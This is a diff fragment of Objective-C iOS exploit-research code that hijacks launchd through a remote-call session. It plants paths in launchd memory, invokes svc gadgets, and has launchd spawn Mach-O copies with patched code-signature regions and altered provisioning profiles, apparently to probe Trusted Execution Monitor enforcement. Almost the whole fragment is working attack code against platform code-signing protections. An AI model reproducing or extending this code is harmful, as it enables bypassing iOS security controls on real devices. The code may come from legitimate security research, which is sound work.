+                            uint64_t svcArgs[3] = { (uint64_t)(int64_t)lfd, 59, structAddr };
+                            svcOK = KPRSessionCallSvc(&ls, svcLD, 406, svcArgs, 3, 8000, &retX0, &cpsrVal, srep, "v6.fb.f59");
+                        }
+                        if (lfd >= 0 && ls.havePending) {
+                            uint64_t ca[1] = { (uint64_t)(int64_t)lfd };
+                            uint64_t cr = 0;
+                            KPRSessionCall(&ls, ldCtx.closeFn, ca, 1, NULL, 0, 5000, &cr, srep, "v6.fb.close");
+                        }
+                        KPXT4_LdUnlink(&ldCtx, laPath, ioRep);
+                        fbDone++;
+                        BOOL carry = (cpsrVal & 0x20000000) != 0;
+                        uint32_t sysErr = carry ? (uint32_t)(retX0 & 0xffffffffULL) : 0;
+                        KPXT4Out(report, @"[FB f59 launchd] label=%@ kind=%@ copied=%d lfd=%d svcOK=%d retX0=0x%llx rawInt=%d carry=%d sysErr=%u cpsr=0x%llx pending=%d",
+                                 lbl, it[@"kind"], copied, lfd, svcOK, (unsigned long long)retX0,
+                                 (int)(int32_t)(retX0 & 0xffffffffULL), carry, sysErr, (unsigned long long)cpsrVal, ls.havePending);
+                        KPXT4SetDurableStage([NSString stringWithFormat:@"v6_fb_done label=%@ svcOK=%d ret=0x%llx cpsr=0x%llx", lbl, svcOK, (unsigned long long)retX0, (unsigned long long)cpsrVal]);
+                        if (!ls.havePending) {
+                            KPXT4Out(report, @"Family B session lost pending exception — skipping remaining launchd calls");
+                            break;
+                        }
+                    }
+                }
+                KPXT4Out(report, @"Family B done: %lu launchd fcntl calls completed", (unsigned long)fbDone);
+            } else {
+                KPXT4Out(report, @"svc gadget not found — skipping Family B");
             }
-            KPXT4Out(report, @"[preflight] baseExec on %@ ok=%d (directLink=%d size=%lu)",
-                     baseDir, baseExecOK, baseLinkOK, (unsigned long)srcExecSize);
-            if (!baseExecOK) continue;
 
-            NSString *pDir = [baseDir stringByAppendingPathComponent:@"Pre.app"];
-            KPXT_LdMkdirChmod(&ldCtx, pDir, 0755, ioRep);
-            NSString *pExec = [pDir stringByAppendingPathComponent:execName];
-            NSString *pProv = [pDir stringByAppendingPathComponent:@"embedded.mobileprovision"];
-            NSString *pInfo = [pDir stringByAppendingPathComponent:@"Info.plist"];
-            KPXT4_LdUnlink(&ldCtx, pExec, ioRep);
-            BOOL peLink = KPXT4_LdLink(&ldCtx, baseExec, pExec, ioRep);
-            if (!peLink) peLink = KPXT_LdCopyDataFile(&ldCtx, srcExecPath, pExec, srcExecSize, ioRep);
+            // Family C: posix_spawn via launchd of FRESH-INODE Mach-O copies (real copy, never hardlink)
+            KPXT4SetDurableStage(@"v6_familyC_start");
+            NSString *stageExecLocal = [docsDir stringByAppendingPathComponent:@"txm6_stage_exec.bin"];
+            NSString *stageProfLocal = [docsDir stringByAppendingPathComponent:@"txm6_stage_prof.bin"];
+            NSString *stageInfoLocal = [docsDir stringByAppendingPathComponent:@"txm6_stage_info.plist"];
+            [infoData writeToFile:stageInfoLocal atomically:YES];
 
-            [origCMS writeToFile:tmpCmsLocal atomically:YES];
-            BOOL wp = KPXT_LdCopyDataFile(&ldCtx, tmpCmsLocal, pProv, origCMS.length, ioRep);
-            BOOL wi = KPXT_LdCopyDataFile(&ldCtx, tmpInfoLocal, pInfo, infoData.length, ioRep);
-            KPXT4_LdChmod(&ldCtx, pExec, 0755, ioRep);
-            KPXT4Out(report, @"[preflight] Pre.app file setup on %@ exec=%d prov=%d info=%d", baseDir, peLink, wp, wi);
-            if (!(peLink && wp && wi)) continue;
+            NSMutableArray<NSDictionary *> *cRuns = [NSMutableArray array];
+            [cRuns addObject:@{@"label": @"c-base-orig", @"kind": @"BASE", @"trigger": @NO, @"execData": srcMacho, @"prov": origCMS}];
+            for (NSDictionary *pv in profVariants) {
+                [cRuns addObject:@{@"label": pv[@"label"], @"kind": pv[@"kind"], @"trigger": pv[@"trigger"],
+                                   @"execData": srcMacho, @"prov": pv[@"cms"]}];
+            }
+            for (NSDictionary *cv in csVariants) {
+                BOOL fits = [cv[@"fits"] boolValue];
+                NSData *patched = fits ? KPXT6PatchMachoCSRegion(srcMacho, cv[@"sb"], csDataOff, csDataSize, NULL) : nil;
+                if (patched) {
+                    [cRuns addObject:@{@"label": [@"cscms-" stringByAppendingString:cv[@"label"]], @"kind": cv[@"kind"], @"trigger": cv[@"trigger"],
+                                       @"execData": patched, @"prov": origCMS}];
+                } else {
+                    KPXT4Out(report, @"[%@] skip exec cscms variant (fits=%d sbLen=%lu > dataSize=%u)", cv[@"label"], fits,
+                             (unsigned long)[cv[@"sb"] length], csDataSize);
+                }
+            }
+            // Combined cscms + prof pair (sa)
+            NSDictionary *saSafeProf = profVariants.count >= 1 ? profVariants[0] : nil;
+            NSDictionary *saTrigProf = profVariants.count >= 2 ? profVariants[1] : nil;
+            if (saSafeProf && saTrigProf && csVariants.count >= 2) {
+                NSDictionary *csS = csVariants[0], *csT = csVariants[1];
+                if ([csS[@"fits"] boolValue] && [csT[@"fits"] boolValue]) {
+                    NSData *pS = KPXT6PatchMachoCSRegion(srcMacho, csS[@"sb"], csDataOff, csDataSize, NULL);
+                    NSData *pT = KPXT6PatchMachoCSRegion(srcMacho, csT[@"sb"], csDataOff, csDataSize, NULL);
+                    if (pS && pT) {
+                        [cRuns addObject:@{@"label": @"both-sa-SAFE", @"kind": @"SAFE", @"trigger": @NO, @"execData": pS, @"prov": saSafeProf[@"cms"]}];
+                        [cRuns addObject:@{@"label": @"both-sa-TRIG", @"kind": @"TRIG", @"trigger": @YES, @"execData": pT, @"prov": saTrigProf[@"cms"]}];
+                    }
+                }
+            }
 
-            KPXT4SetDurableStage([NSString stringWithFormat:@"preflight_spawn baseDir=%@", baseDir]);
-            BOOL plantedPath = KPRPlantString(&ls, setjmpFn, pathAddr, pExec.UTF8String, report, "txm4.pf_path");
-            if (!plantedPath) continue;
-            KPRSpawnResult sr = (KPRSpawnResult){0};
-            sr.spawnRet = -999;
-            NSMutableString *wrep = [[NSMutableString alloc] init];
+            NSUInteger cSpawnOK = 0, cDone = 0, cSafe = 0, cTrig = 0;
+            BOOL ldBroken = NO;
             uint64_t extraArgs[1] = { childArgAddr };
-            KPRLaunchdSpawnAndCapture(&ls, fnAdjust, lbuf, pathAddr, extraArgs, 1,
-                                      docsDir, [NSString stringWithFormat:@"pf%lu", (unsigned long)ciIdx],
-                                      1500, YES, &sr, wrep);
-            KPXT4Out(report, @"[preflight] BASELINE orig-profile launchd spawn on %@: called=%d ret=%d pid=%d wait=%d st=0x%x running=%d havePending=%d",
-                     baseDir, sr.called, sr.spawnRet, (int)sr.childPid, sr.haveWait,
-                     (unsigned int)(sr.waitStatus & 0xffff), sr.stillRunning, ls.havePending);
-            if (!sr.called || !ls.havePending) {
-                ldBroken = YES;
-                KPXT4Out(report, @"[preflight] RemoteCall session anomaly during preflight on %@ — stopping", baseDir);
-                break;
-            }
-            if (sr.spawnRet == 0) {
-                selectedWorkRoot = baseDir;
-                baselineOKCount++;
-            }
-        }
 
-        if (!selectedWorkRoot) {
-            KPXT4Out(report, @"VERDICT: PREFLIGHT_NO_EXECUTABLE_BASEDIR (baseline original-profile spawn did not return ret=0 in any candidate dir; see preflight ret codes above)");
-            self.statusSummary = @"No executable base dir (baseline spawn ret!=0)";
-            KPXT4SetDurableStage(@"failed_preflight_no_exec_basedir");
+            for (NSUInteger ri = 0; ri < cRuns.count; ri++) {
+                @autoreleasepool {
+                    if (ldBroken || !ls.havePending) {
+                        ldBroken = YES;
+                        break;
+                    }
+                    NSDictionary *it = cRuns[ri];
+                    NSString *label = it[@"label"];
+                    NSData *execData = it[@"execData"];
+                    NSData *prov = it[@"prov"];
+                    KPXT4SetDurableStage([NSString stringWithFormat:@"v6_fc_prep label=%@ idx=%lu/%lu kind=%@", label, (unsigned long)ri, (unsigned long)cRuns.count, it[@"kind"]]);
+
+                    NSString *bDir = [workRoot stringByAppendingPathComponent:[NSString stringWithFormat:@"C%lu.app", (unsigned long)ri]];
+                    KPXT_LdMkdirChmod(&ldCtx, bDir, 0755, ioRep);
+                    NSString *execPath = [bDir stringByAppendingPathComponent:execName];
+                    NSString *pPath = [bDir stringByAppendingPathComponent:@"embedded.mobileprovision"];
+                    NSString *iPath = [bDir stringByAppendingPathComponent:@"Info.plist"];
+
+                    KPXT4_LdUnlink(&ldCtx, execPath, ioRep);
+                    [execData writeToFile:stageExecLocal atomically:YES];
+                    [prov writeToFile:stageProfLocal atomically:YES];
+
+                    BOOL execOK = KPXT_LdCopyDataFile(&ldCtx, stageExecLocal, execPath, execData.length, ioRep);
+                    BOOL provOK = KPXT_LdCopyDataFile(&ldCtx, stageProfLocal, pPath, prov.length, ioRep);
+                    BOOL infoOK = KPXT_LdCopyDataFile(&ldCtx, stageInfoLocal, iPath, infoData.length, ioRep);
+                    KPXT4_LdChmod(&ldCtx, execPath, 0755, ioRep);
+                    KPXT4_LdChmod(&ldCtx, pPath, 0644, ioRep);
+                    KPXT4_LdChmod(&ldCtx, iPath, 0644, ioRep);
+
+                    if (!(execOK && provOK && infoOK)) {
+                        KPXT4Out(report, @"[%@] file setup failed exec=%d prov=%d info=%d — skipping spawn (fresh copy required, no hardlink fallback)",
+                                 label, execOK, provOK, infoOK);
+                        continue;
+                    }
+
+                    KPXT4SetDurableStage([NSString stringWithFormat:@"v6_fc_spawn label=%@ kind=%@ execLen=%lu provLen=%lu",
+                                          label, it[@"kind"], (unsigned long)execData.length, (unsigned long)prov.length]);
+                    BOOL planted = KPRPlantString(&ls, setjmpFn, pathAddr, execPath.UTF8String, srep, "txm6.exec_path");
+                    KPRSpawnResult sr = (KPRSpawnResult){0};
+                    sr.spawnRet = -999;
+                    NSMutableString *wrep = [[NSMutableString alloc] init];
+                    if (planted) {
+                        KPRLaunchdSpawnAndCapture(&ls, fnAdjust, lbuf, pathAddr, extraArgs, 1,
+                                                  docsDir, [NSString stringWithFormat:@"c%lu", (unsigned long)ri],
+                                                  1500, YES, &sr, wrep);
+                    }
+                    cDone++;
+                    int st = sr.waitStatus & 0xffff;
+                    int termsig = st & 0x7f;
+                    if (sr.spawnRet == 0) cSpawnOK++;
+                    if ([it[@"trigger"] boolValue]) cTrig++; else cSafe++;
+                    NSString *co = sr.childOutput;
+                    NSString *coShort = co.length ? [co substringToIndex:MIN(co.length, (NSUInteger)160)] : @"";
+                    coShort = [coShort stringByReplacingOccurrencesOfString:@"\n" withString:@" | "];
+                    KPXT4Out(report, @"[%@] fresh-copy launchd spawn: called=%d ret=%d pid=%d haveWait=%d st=0x%x termsig=%d running=%d pending=%d childOut=%@",
+                             label, sr.called, sr.spawnRet, (int)sr.childPid, sr.haveWait,
+                             (unsigned)st, termsig, sr.stillRunning, ls.havePending, coShort);
+                    KPXT4SetDurableStage([NSString stringWithFormat:@"v6_fc_done label=%@ ret=%d st=0x%x", label, sr.spawnRet, (unsigned)st]);
+                    if (!planted || !sr.called || !ls.havePending) {
+                        ldBroken = YES;
+                        KPXT4Out(report, @"[%@] RemoteCall session anomaly — stopping loop for clean restore", label);
+                    }
+                }
+            }
+
+            NSString *verdict = (!ldBroken && cDone == cRuns.count) ? @"V6_MATRIX_COMPLETE_NO_REBOOT" : @"V6_MATRIX_STOPPED_OR_BROKEN";
+            KPXT4Out(report, @"Summary: FA_calls=%lu FB_done_in_order csVariants=%lu profVariants=%lu cRuns=%lu cDone=%lu cSpawnOK=%lu cSafe=%lu cTrig=%lu ldBroken=%d",
+                     (unsigned long)faDone, (unsigned long)csVariants.count, (unsigned long)profVariants.count,
+                     (unsigned long)cRuns.count, (unsigned long)cDone, (unsigned long)cSpawnOK,
+                     (unsigned long)cSafe, (unsigned long)cTrig, ldBroken);
+            KPXT4Out(report, @"VERDICT: %@", verdict);
+            self.statusSummary = [NSString stringWithFormat:@"FA=%lu cRuns=%lu/%lu spawnOK=%lu trig=%lu broken=%d",
+                                  (unsigned long)faDone, (unsigned long)cDone, (unsigned long)cRuns.count,
+                                  (unsigned long)cSpawnOK, (unsigned long)cTrig, ldBroken];
+            self.lastRunPassed = NO;
+            [KPLog.shared clearBreadcrumb];
+            KPXT4SetDurableStage([NSString stringWithFormat:@"v6_module_completed verdict=%@", verdict]);
             return report;
-        }
-
-        KPXT4Out(report, @"SELECTED WORK ROOT: %@ (baseline original profile spawn ret=0 proven)", selectedWorkRoot);
-        KPXT4SetDurableStage([NSString stringWithFormat:@"workroot_selected %@", selectedWorkRoot]);
-
-        // Reuse _base_exec in selectedWorkRoot (already created & valid). Ensure it exists; recreate if needed.
-        NSString *baseExec = [selectedWorkRoot stringByAppendingPathComponent:@"_base_exec"];
-        NSMutableString *ioRep = [[NSMutableString alloc] init];
-
-        for (NSUInteger ri = 0; ri < runPlan.count; ri++) {
-            if (ldBroken) break;
-            NSDictionary *item = runPlan[ri];
-            NSString *label = item[@"label"];
-            BOOL isTrig = [item[@"trigger"] boolValue];
-            NSData *cms = item[@"cms"];
-            NSString *kind = item[@"kind"];
-
-            KPXT4SetDurableStage([NSString stringWithFormat:@"prep label=%@ idx=%lu/%lu", label, (unsigned long)ri, (unsigned long)runPlan.count]);
-
-            NSString *bDir = [selectedWorkRoot stringByAppendingPathComponent:[NSString stringWithFormat:@"R%lu.app", (unsigned long)ri]];
-            KPXT_LdMkdirChmod(&ldCtx, bDir, 0755, ioRep);
-            NSString *execPath = [bDir stringByAppendingPathComponent:execName];
-            NSString *pPath = [bDir stringByAppendingPathComponent:@"embedded.mobileprovision"];
-            NSString *iPath = [bDir stringByAppendingPathComponent:@"Info.plist"];
-
-            KPXT4_LdUnlink(&ldCtx, execPath, ioRep);
-            BOOL execOK = KPXT4_LdLink(&ldCtx, baseExec, execPath, ioRep);
-            if (!execOK) execOK = KPXT_LdCopyDataFile(&ldCtx, srcExecPath, execPath, srcExecSize, ioRep);
-
-            [cms writeToFile:tmpCmsLocal atomically:YES];
-            BOOL provOK = KPXT_LdCopyDataFile(&ldCtx, tmpCmsLocal, pPath, cms.length, ioRep);
-            BOOL infoOK = KPXT_LdCopyDataFile(&ldCtx, tmpInfoLocal, iPath, infoData.length, ioRep);
-            KPXT4_LdChmod(&ldCtx, execPath, 0755, ioRep);
-            KPXT4_LdChmod(&ldCtx, pPath, 0644, ioRep);
-            KPXT4_LdChmod(&ldCtx, iPath, 0644, ioRep);
-
-            if (!(execOK && provOK && infoOK)) {
-                KPXT4Out(report, @"[%@] launchd file setup failed exec=%d prov=%d info=%d — skipping spawn", label, execOK, provOK, infoOK);
-                continue;
+        } @finally {
+            if (lsStarted && ls.active) {
+                if (lbuf && ls.havePending) {
+                    uint64_t freeFn = KPRTargetFn(KPRFnAddr("free"), ldFnAdjust);
+                    uint64_t fa[1] = { lbuf };
+                    uint64_t fr = 0;
+                    NSMutableString *frep = [[NSMutableString alloc] init];
+                    KPRSessionCall(&ls, freeFn, fa, 1, NULL, 0, 5000, &fr, frep, "txm6.free");
+                    lbuf = 0;
+                }
+                NSMutableString *srep2 = [[NSMutableString alloc] init];
+                BOOL clean = KPRSessionStop(&ls, srep2, "txm6-ld");
+                lsStarted = NO;
+                KPXT4Out(report, @"launchd session stop restore: clean=%d", clean);
             }
-
-            KPXT4Out(report, @"[%@] launchd file setup OK (provLen=%lu baseDir=%@)", label, (unsigned long)cms.length, selectedWorkRoot);
-
-            KPXT4SetDurableStage([NSString stringWithFormat:@"ld_spawn_call label=%@ kind=%@ (TXM_RISK_%@ profLen=%lu)",
-                                  label, kind, isTrig ? @"TRIGGER" : @"SAFE_NONTRIG", (unsigned long)cms.length]);
-            KPXT4WriteTraceSync([NSString stringWithFormat:@"ABOUT_TO_LD_SPAWN %@ kind=%@ cmsLen=%lu path=%@", label, kind, (unsigned long)cms.length, execPath]);
-
-            BOOL planted = KPRPlantString(&ls, setjmpFn, pathAddr, execPath.UTF8String, report, "txm4.exec_path");
-            if (!planted) {
-                KPXT4Out(report, @"[%@] plant execPath failed — disabling further spawns", label);
-                ldBroken = YES;
-                break;
-            }
-            KPRSpawnResult sr = (KPRSpawnResult){0};
-            sr.spawnRet = -999;
-            NSMutableString *wrep = [[NSMutableString alloc] init];
-            uint64_t extraArgs[1] = { childArgAddr };
-            KPRLaunchdSpawnAndCapture(&ls, fnAdjust, lbuf, pathAddr, extraArgs, 1,
-                                      docsDir, [NSString stringWithFormat:@"r%lu", (unsigned long)ri],
-                                      1500, YES, &sr, wrep);
-            KPXT4Out(report, @"[%@] launchd posix_spawn: called=%d ret=%d pid=%d wait=%d st=0x%x running=%d havePending=%d",
-                     label, sr.called, sr.spawnRet, (int)sr.childPid, sr.haveWait,
-                     (unsigned int)(sr.waitStatus & 0xffff), sr.stillRunning, ls.havePending);
-            if (sr.spawnRet == 0) ldSpawnOKRuns++;
-            if ([kind isEqualToString:@"BASELINE"] && sr.spawnRet == 0) baselineOKCount++;
-            if (isTrig) trigCompleted++; else safeCompleted++;
-
-            KPXT4SetDurableStage([NSString stringWithFormat:@"post_spawn_check label=%@", label]);
-            if (!sr.called || !ls.havePending) {
-                ldBroken = YES;
-                KPXT4Out(report, @"[%@] launchd RemoteCall pending/call anomaly — stopping loop for clean restore", label);
-            }
+            unlink([docsDir stringByAppendingPathComponent:@"txm6_stage_exec.bin"].fileSystemRepresentation);
+            unlink([docsDir stringByAppendingPathComponent:@"txm6_stage_prof.bin"].fileSystemRepresentation);
         }
-
-        NSString *finalVerdict = nil;
-        if (!ldBroken && trigCompleted > 0) {
-            finalVerdict = @"V4_SEQUENTIAL_X509_CHAIN_TEST_COMPLETE_NO_REBOOT";
-        } else if (ldBroken) {
-            finalVerdict = @"V4_SESSION_OR_LINK_BROKEN_STOPPED";
-        } else {
-            finalVerdict = @"V4_INCOMPLETE_RUNS";
-        }
-        self.statusSummary = [NSString stringWithFormat:@"safe=%lu trig=%lu ldSpawnOK=%lu broken=%d",
-                              (unsigned long)safeCompleted, (unsigned long)trigCompleted,
-                              (unsigned long)ldSpawnOKRuns, ldBroken];
-        self.lastRunPassed = NO;
-        KPXT4Out(report, @"Summary: baselineOK=%lu safeCompleted=%lu trigCompleted=%lu ldSpawnOK=%lu ldBroken=%d",
-                 (unsigned long)baselineOKCount, (unsigned long)safeCompleted, (unsigned long)trigCompleted,
-                 (unsigned long)ldSpawnOKRuns, ldBroken);
-        KPXT4Out(report, @"VERDICT: %@", finalVerdict);
-        [KPLog.shared clearBreadcrumb];
-        KPXT4SetDurableStage([NSString stringWithFormat:@"module_completed verdict=%@", finalVerdict]);
-        return report;
-    } @finally {
-        if (lsStarted && ls.active) {
-            if (lbuf && ls.havePending) {
-                uint64_t freeFn = KPRTargetFn(KPRFnAddr("free"), ldFnAdjust);
-                uint64_t fa[1] = { lbuf };
-                uint64_t fr = 0;
-                NSMutableString *frep = [[NSMutableString alloc] init];
-                KPRSessionCall(&ls, freeFn, fa, 1, NULL, 0, 5000, &fr, frep, "txm4.free");
-                lbuf = 0;
-            }
-            NSMutableString *srep2 = [[NSMutableString alloc] init];
-            BOOL clean = KPRSessionStop(&ls, srep2, "txm4-ld");
-            lsStarted = NO;
-            KPXT4Out(report, @"launchd session stop restore: clean=%d (guardRestored inside helper)", clean);
-        }
-        unlink(tmpCmsLocal.fileSystemRepresentation);
-    }
     } @finally {
         KPS3EndBulkSession(bulkActive, report);
     }
